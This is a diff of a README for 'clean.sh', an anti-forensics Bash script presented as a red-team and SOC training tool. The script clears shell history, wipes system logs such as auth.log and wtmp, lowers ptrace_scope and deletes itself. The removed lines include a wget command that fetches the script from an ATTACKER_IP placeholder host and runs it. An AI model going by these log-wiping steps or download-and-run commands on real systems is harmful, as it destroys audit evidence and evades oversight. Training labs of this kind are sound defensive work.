@@ -1,33 +1,33 @@
-- Usage 🙌
+# clean.sh — Anti-Forensics Log Wiper (Lab Only)
 
- Anti-Forensics Bash Script: SSH Log Wiper
-This project demonstrates how attackers may clean up their traces after gaining remote access to a Linux system via SSH. It includes a Bash script that performs full cleanup of forensic artifacts, simulating realistic attacker behavior for Red Team or SOC training labs.
+A Bash script that demonstrates how an attacker might clean up traces after gaining access to a Linux system. Built for red-team and SOC training labs, to understand what forensic artifacts look like — and what their absence looks like.
 
-🎯 Features
-Clears .bash_history and disables history logging
+## What it does
 
-Wipes key system log files: auth.log, syslog, wtmp, btmp, etc.
+After a confirmation prompt, the script:
 
-Deletes temporary files from /tmp and /var/tmp
+- Clears Bash history and unsets `HISTFILE`
+- Wipes key system logs: `wtmp`, `btmp`, `lastlog`, `auth.log`, `syslog`, `messages`, `user.log`
+- Deletes temporary files in `/tmp` and `/var/tmp`
+- Optionally lowers `ptrace_scope`
+- Offers to reboot, and deletes itself either way
 
-Optionally lowers ptrace_scope for stealth
+A short write-up (`Cleaner.pdf`) is included in the repo.
 
-Prompts user to optionally reboot the system
+## How to run
 
-Self-destructs: deletes itself after execution or reboot
-
-🧪 Lab Setup
-Attacker: Kali Linux (hosts the script over HTTP)
-
-Victim: Ubuntu server (pulls script via wget or curl and executes)
-
-⚠️ Disclaimer
-This script is for educational and red team lab use only.
-Do not use on production environments or without permission.
-
-💡 Example Use
+In a lab VM only:
 
 ```bash
-wget http://<ATTACKER_IP>:8080/clean.sh -O /tmp/clean.sh
-chmod +x /tmp/clean.sh
-bash /tmp/clean.sh
+chmod +x clean.sh
+sudo ./clean.sh
+```
+
+## Requirements
+
+- A disposable Linux lab machine (for example, an Ubuntu VM you snapshot first)
+- Root/sudo, since it writes to `/var/log`
+
+## Disclaimer
+
+Educational and lab use only. This destroys logs permanently. Never run it on a production system or any machine you do not own.
